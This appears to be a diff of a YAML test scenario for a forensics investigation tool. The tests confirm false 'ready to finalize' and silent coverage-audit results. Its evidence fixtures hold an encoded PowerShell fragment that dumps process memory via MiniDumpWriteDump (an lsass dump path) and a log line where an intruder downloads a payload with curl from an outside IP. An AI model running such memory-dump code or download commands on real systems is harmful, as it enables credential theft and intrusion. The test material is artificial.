+      AG4AaQBEAHUAbQBwAFcAcgBpAHQAZQBEAHUAbQBwACAAPQAgACQAVwBFAFIATgBhAHQAaQB2AGUA
+      TQBlAHQAaABvAGQAcwAuAEcAZQB0AE0AZQB0AGgAbwBkACgAJwBNAGkAbgBpAEQAdQBtAHAAVwBy
+      AGkAdABlAEQAdQBtAHAAJwAsACAAJABGAGwAYQBnAHMAKQANAAoACQAJACQATQBpAG4AaQBEAHUA
+      bQBwAFcAaQB0AGgARgB1AGwAbABNAGUAbQBvAHIAeQAgAD0AIABbAFUASQBuAHQAMwAyAF0AIAAy
+      AA0ACgAJAA0ACgAJAAkACQANAAoACQAJAAkAIAAgACMADQAKAAkACQAkAFAAcgBvAGMAZQBzAHMA
+      SQBkACAAPQAgACQAUAByAG8AYwBlAHMAcwAuAEkAZAANAAoACQAJACQAUAByAG8AYwBlAHMAcwBO
+      AGEAbQBlACAAPQAgACQAUAByAG8AYwBlAHMAcwAuAE4AYQBtAGUADQAKAAkACQAkAFAAcgBvAGMA
+      ZQBzAHMASABhAG4AZABsAGUAIAA9ACAAJABQAHIAbwBjAGUAcwBzAC4ASABhAG4AZABsAGUADQAK
+      AAkACQAkAFAAcgBvAGMAZQBzAHMARgBpAGwAZQBOAGEAbQBlACAAPQAgACIAJAAoACQAUAByAG8A
+      YwBlAHMAcwBOAGEAbQBlACkALgBkAG0AcAAiAA0ACgAJAAkADQAKAAkACQAkAFAAcgBvAGMAZQBz
+      AHMARAB1AG0AcABQAGEAdABoACAAPQAgAEoAbwBpAG4ALQBQAGEAdABoACAAJABEAHUAbQBwAEYA
+      aQBsAGUAUABhAHQAaAAgACQAUAByAG8AYwBlAHMAcwBGAGkAbABlAE4AYQBtAGUADQAKAAkACQAN
+      AAoACQAJACQARgBpAGwAZQBTAHQAcgBlAGEAbQAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAA
+      SQBPAC4ARgBpAGwAZQBTAHQAcgBlAGEAbQAoACQAUAByAG8AYwBlAHMAcwBEAHUAbQBwAFAAYQB0
+      AGgALAAgAFsASQBPAC4ARgBpAGwAZQBNAG8AZABlAF0AOgA6AEMAcgBlAGEAdABlACkADQAKAAkA
+      CQAJACAAIAANAAoACQAJACQAUgBlAHMAdQBsAHQAIAA9ACAAJABNAGkAbgBpAEQAdQBtAHAAVwBy
+      AGkAdABlAEQAdQBtAHAALgBJAG4AdgBvAGsAZQAoACQAbgB1AGwAbAAsACAAQAAoACQAUAByAG8A
+      YwBlAHMAcwBIAGEAbgBkAGwAZQAsAA0ACgAJAAkACQAJAAkACQAJAAkACQAJAAkACQAJACQAUABy
+      AG8AYwBlAHMAcwBJAGQALAANAAoACQAJAAkACQAJAAkACQAJAAkACQAJAAkACQAkAEYAaQBsAGUA
+      UwB0AHIAZQBhAG0ALgBTAGEAZgBlAEYAaQBsAGUASABhAG4AZABsAGUALAANAAoACQAJAAkACQAJ
+      AAkACQAJAAkACQAJAAkACQAkAE0AaQBuAGkARAB1AG0AcABXAGkAdABoAEYAdQBsAGwATQBlAG0A
+      bwByAHkALAANAAoACQAJAAkACQAJAAkACQAJAAkACQAJAAkACQBbAEkAbgB0AFAAdAByAF0AOgA6
+      AFoAZQByAG8ALAANAAoACQAJAAkACQAJAAkACQAJAAkACQAJAAkACQBbAEkAbgB0AFAAdAByAF0A
+      OgA6AFoAZQByAG8ALAANAAoACQAJAAkACQAJAAkACQAJAAkACQAJAAkACQBbAEkAbgB0AFAAdABy
+      AF0AOgA6AFoAZQByAG8AKQApAA0ACgAJAAkACQAgACAADQAKAAkACQAkAEYAaQBsAGUAUwB0AHIA
+      ZQBhAG0ALgBDAGwAbwBzAGUAKAApAA0ACgAJAAkADQAKAAkACQBpAGYAIAAoAC0AbgBvAHQAIAAk
+      AFIAZQBzAHUAbAB0ACkADQAKAAkACQB7AA0ACgAJAAkACQAkAEUAeABjAGUAcAB0AGkAbwBuACAA
+      PQAgAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABDAG8AbQBwAG8AbgBlAG4AdABNAG8AZABlAGwALgBX
+      AGkAbgAzADIARQB4AGMAZQBwAHQAaQBvAG4ADQAKAAkACQAJACQARQB4AGMAZQBwAHQAaQBvAG4A
+      TQBlAHMAcwBhAGcAZQAgAD0AIAAiACQAKAAkAEUAeABjAGUAcAB0AGkAbwBuAC4ATQBlAHMAcwBh
+      AGcAZQApACAAKAAkACgAJABQAHIAbwBjAGUAcwBzAE4AYQBtAGUAKQA6ACQAKAAkAFAAcgBvAGMA
+      ZQBzAHMASQBkACkAKQAiAA0ACgAJAAkACQANAAoACQAJAAkAIwAgAFIAZQBtAG8AdgBlACAAYQBu
+      AHkAIABwAGEAcgB0AGkAYQBsAGwAeQAgAHcAcgBpAHQAdABlAG4AIABkAHUAbQBwACAAZgBpAGwA
+      ZQBzAC4AIABGAG8AcgAgAGUAeABhAG0AcABsAGUALAAgAGEAIABwAGEAcgB0AGkAYQBsACAAZAB1
+      AG0AcAAgAHcAaQBsAGwAIABiAGUAIAB3AHIAaQB0AHQAZQBuAA0ACgAJAAkACQAjACAAaQBuACAA
+      dABoAGUAIABjAGEAcwBlACAAdwBoAGUAbgAgADMAMgAtAGIAaQB0ACAAUABvAHcAZQByAFMAaABl
+      AGwAbAAgAHQAcgBpAGUAcwAgAHQAbwAgAGQAdQBtAHAAIABhACAANgA0AC0AYgBpAHQAIABwAHIA
+      bwBjAGUAcwBzAC4ADQAKAAkACQAJAFIAZQBtAG8AdgBlAC0ASQB0AGUAbQAgACQAUAByAG8AYwBl
+      AHMAcwBEAHUAbQBwAFAAYQB0AGgAIAAtAEUAcgByAG8AcgBBAGMAdABpAG8AbgAgAFMAaQBsAGUA
+      bgB0AGwAeQBDAG8AbgB0AGkAbgB1AGUADQAKAAkACQAJAA0ACgAJAAkACQB0AGgAcgBvAHcAIAAk
+      AEUAeABjAGUAcAB0AGkAbwBuAE0AZQBzAHMAYQBnAGUADQAKAAkACQB9AA0ACgAJAAkAZQBsAHMA
+      ZQANAAoACQAJAHsADQAKAAkACQAJACIATQBlAG0AZAB1AG0AcAAgAGMAbwBtAHAAbABlAHQAZQAh
+      ACIADQAKAAkACQB9AA0ACgAJAA0ACgB9ADIANwBmADAAOABiAGQAYQAtAGMAMwAzADAALQA0ADEA
+      OQBmAC0AYgA4ADMAYgAtAGUAYgA1AGMAMABmADYAOQA5ADkAMwAwAEMAOgBcAFUAcwBlAHIAcwBc
+      AFAAdQBiAGwAaQBjAFwAbABzAGEAcwBzAF8AdwBlAHIAXwBwAHMALgBwAHMAMQAAAABQDwAA
+  - path: "c3/auth.log"
+    text: |
+      Nov 20 03:12:40 web01 sshd[2209]: Failed password for invalid user admin from 198.51.100.23 port 51790 ssh2
+      Nov 20 03:12:44 web01 sshd[2211]: Accepted password for deploy from 198.51.100.23 port 51822 ssh2
+      Nov 20 03:12:44 web01 sshd[2211]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+      Nov 20 03:14:02 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/curl -o /tmp/.x http://203.0.113.7/x
+  - path: "c3/logs/access.log"
+    text: |
+      198.51.100.23 - - [20/Nov/2026:03:10:11 +0000] "GET /wp-login.php HTTP/1.1" 200 4512 "-" "Mozilla/5.0"
+      198.51.100.23 - - [20/Nov/2026:03:10:12 +0000] "POST /wp-login.php HTTP/1.1" 302 0 "-" "Mozilla/5.0"
 stubs:
   - name: fls
     text: |
@@ -44,24 +260,24 @@ stubs:
       time.sleep(300)
       sys.stdout.write("d/d 1312-144-6:\tUsers\nr/r 98765-128-4:\tUsers/jlee/AppData/Local/Temp/update.ps1\n")
 env:
-  PATH: ${STUBS}:${PATH}
+  PATH: "${STUBS}:${PATH}"
 steps:
   - tool: scan_evidence
-    note_ko: "준비: 사건 만들기"
+    note_ko: "[`check_finalize_readiness`(실행 중 batch)] 준비: 사건 만들기"
     args:
-      evidence_path: ${EVIDENCE}
+      evidence_path: ${EVIDENCE}/c1
       case_id: wks-0142
     save:
       TC: tool_call_id
   - tool: start_extraction_batch
-    note_ko: "준비: 오래 걸리는 `run_fls`를 백그라운드로 시작"
+    note_ko: "[`check_finalize_readiness`(실행 중 batch)] 준비: 오래 걸리는 `run_fls`를 백그라운드로 시작"
     args:
       tasks:
         - tool: run_fls
           args:
-            image_path: ${EVIDENCE}/disk/WKS-0142.dd
+            image_path: ${EVIDENCE}/c1/disk/WKS-0142.dd
   - tool: submit_finding
-    note_ko: "준비: 마감 관문을 채우는 발견사항 1"
+    note_ko: "[`check_finalize_readiness`(실행 중 batch)] 준비: 마감 관문을 채우는 발견사항 1"
     args:
       title: "Interactive logon of jlee on WKS-0142"
       description: "jlee logged on interactively before update.ps1 appeared."
@@ -71,7 +287,7 @@ steps:
       sources: ["evtx.Security"]
       event_time_start: "2026-11-20T03:12:44Z"
   - tool: submit_finding
-    note_ko: "준비: 발견사항 2"
+    note_ko: "[`check_finalize_readiness`(실행 중 batch)] 준비: 발견사항 2"
     args:
       title: "PowerShell script dropped in Temp"
       description: "update.ps1 was written under the user's Temp folder."
@@ -81,7 +297,7 @@ steps:
       sources: ["fls.WKS-0142"]
       event_time_start: "2026-11-20T03:14:02Z"
   - tool: submit_finding
-    note_ko: "준비: 발견사항 3"
+    note_ko: "[`check_finalize_readiness`(실행 중 batch)] 준비: 발견사항 3"
     args:
       title: "Scheduled task created for update.ps1"
       description: "A scheduled task runs update.ps1 at logon."
@@ -91,35 +307,78 @@ steps:
       sources: ["registry.SOFTWARE"]
       event_time_start: "2026-11-20T03:15:30Z"
   - tool: submit_narrative
-    note_ko: "준비: 보고서 본문 제출"
+    note_ko: "[`check_finalize_readiness`(실행 중 batch)] 준비: 보고서 본문 제출"
     args:
       narrative: "## Background\nWKS-0142 was imaged after an alert for a PowerShell download cradle.\n\n## Conclusion\nA script was staged in the user's Temp folder."
   - tool: audit_evidence_coverage
-    note_ko: "준비: 인용 점검"
+    note_ko: "[`check_finalize_readiness`(실행 중 batch)] 준비: 인용 점검"
   - tool: audit_tool_coverage
-    note_ko: "준비: 남은 도구 점검"
+    note_ko: "[`check_finalize_readiness`(실행 중 batch)] 준비: 남은 도구 점검"
   - tool: get_investigation_summary
-    note_ko: "결함 호출: 진척 요약"
+    note_ko: "[`check_finalize_readiness`(실행 중 batch)] 결함 호출: 진척 요약"
   - tool: check_finalize_readiness
-    note_ko: "결함 호출: 마감 준비 점검"
+    note_ko: "[`check_finalize_readiness`(실행 중 batch)] 결함 호출: 마감 준비 점검"
   - tool: finalize_report
-    note_ko: "비교 호출: 같은 시점의 마감"
+    note_ko: "[`check_finalize_readiness`(실행 중 batch)] 비교 호출: 같은 시점의 마감"
+  - restart: true
+    note_ko: "[`check_finalize_readiness`(미실행 도구)] 서버를 다시 띄운다. 앞 장면의 실행 중인 묶음이 사건 전환을 막기 때문이다"
+  - tool: scan_evidence
+    note_ko: "[`check_finalize_readiness`(미실행 도구)] 준비: 사건 만들기"
+    args:
+      evidence_path: ${EVIDENCE}/c2
+      case_id: msedgewin10
+  - tool: audit_evidence_coverage
+    note_ko: "[`check_finalize_readiness`(미실행 도구)] 준비: 인용 점검"
+  - tool: audit_tool_coverage
+    note_ko: "[`check_finalize_readiness`(미실행 도구)] 준비: 남은 도구 점검"
+  - tool: check_finalize_readiness
+    note_ko: "[`check_finalize_readiness`(미실행 도구)] 결함 호출: 마감 관문 확인"
+  - tool: get_investigation_summary
+    note_ko: "[`check_finalize_readiness`(미실행 도구)] 결함 호출: 남은 작업 확인"
+  - tool: scan_evidence
+    note_ko: "[`audit_tool_coverage`(건너뛴 유형)] 준비: 사건 만들기"
+    args:
+      evidence_path: ${EVIDENCE}/c3
+      case_id: web01-2026-11
+  - tool: audit_tool_coverage
+    note_ko: "[`audit_tool_coverage`(건너뛴 유형)] 결함 호출: 아무 도구도 돌리지 않은 상태에서 남은 도구 점검"
 expect:
   - step: 2
-    note_ko: "묶음이 시작된다"
+    note_ko: "[`check_finalize_readiness`(실행 중 batch)] 묶음이 시작된다"
     regex: '"status": "submitted"'
   - step: 9
-    note_ko: "진척 요약은 마감 준비가 됐다고 하고 남은 작업이 없다"
+    note_ko: "[`check_finalize_readiness`(실행 중 batch)] 진척 요약은 마감 준비가 됐다고 하고 남은 작업이 없다"
     regex: '"remaining_work": \[\],\s*"ready_to_finalize": true,\s*"finalize_blockers": "none"'
   - step: 9
-    note_ko: "진척 요약에 실행 중인 묶음이 없다"
+    note_ko: "[`check_finalize_readiness`(실행 중 batch)] 진척 요약에 실행 중인 묶음이 없다"
     not_regex: '(?i)bg_[0-9a-f]+|running|pending'
   - step: 10
-    note_ko: "마감 점검은 모든 관문이 통과했다고 한다"
+    note_ko: "[`check_finalize_readiness`(실행 중 batch)] 마감 점검은 모든 관문이 통과했다고 한다"
     contains: "All gates pass. You may call finalize_report."
   - step: 10
-    note_ko: "마감 점검 결과에 실행 중인 묶음이 없다"
+    note_ko: "[`check_finalize_readiness`(실행 중 batch)] 마감 점검 결과에 실행 중인 묶음이 없다"
     not_regex: '(?i)bg_[0-9a-f]+|running|pending'
   - step: 11
-    note_ko: "같은 시점의 마감은 실행 중인 묶음 때문에 막힌다"
+    note_ko: "[`check_finalize_readiness`(실행 중 batch)] 같은 시점의 마감은 실행 중인 묶음 때문에 막힌다"
     regex: '"status": "blocked",\s*"error_message": "Cannot finalize: batch bg_[0-9a-f]+ still has 1 running and 0 pending jobs'
+  - step: 15
+    note_ko: "[`check_finalize_readiness`(미실행 도구)] 점검이 실행하지 않은 도구 3개를 찾는다"
+    regex: '"total_gaps": 3,[\s\S]*"tools_not_run": \[\s*"run_evtx_parser",\s*"run_hayabusa",\s*"index_evtx_file"\s*\]'
+  - step: 16
+    note_ko: "[`check_finalize_readiness`(미실행 도구)] 점검 관문은 그 빈 곳과 상관없이 통과다"
+    regex: '"name": "audit_tools_called",\s*"passed": true'
+  - step: 17
+    note_ko: "[`check_finalize_readiness`(미실행 도구)] 남은 작업 목록에 실행하지 않은 도구가 하나도 없다"
+    regex: '"remaining_work": \[(?:(?!run_|index_evtx|tools_not_run|total_gaps)[^\]])*\]'
+  - step: 17
+    note_ko: "[`check_finalize_readiness`(미실행 도구)] 마감 차단 사유에도 실행하지 않은 도구가 없다"
+    regex: '"finalize_blockers": \[(?:(?!run_evtx|run_hayabusa|index_evtx)[^\]])*\]'
+  - step: 18
+    note_ko: "[`audit_tool_coverage`(건너뛴 유형)] 증거 2개가 `log_file`과 `log_directory`로 분류된다"
+    regex: '"type_summary": \{\s*"log_file": 1,\s*"log_directory": 1\s*\},\s*"total_items": 2'
+  - step: 19
+    note_ko: "[`audit_tool_coverage`(건너뛴 유형)] 점검은 증거 0개, 빈 곳 0개로 success를 돌려준다"
+    regex: '"status": "success",\s*"evidence_items": 0,\s*"total_gaps": 0,\s*"coverage": \[\]'
+  - step: 19
+    note_ko: "[`audit_tool_coverage`(건너뛴 유형)] 점검에서 뺀 항목이나 유형을 알리는 말이 없다"
+    not_regex: '(?i)unsupported|not covered|excluded|log_file|log_directory'
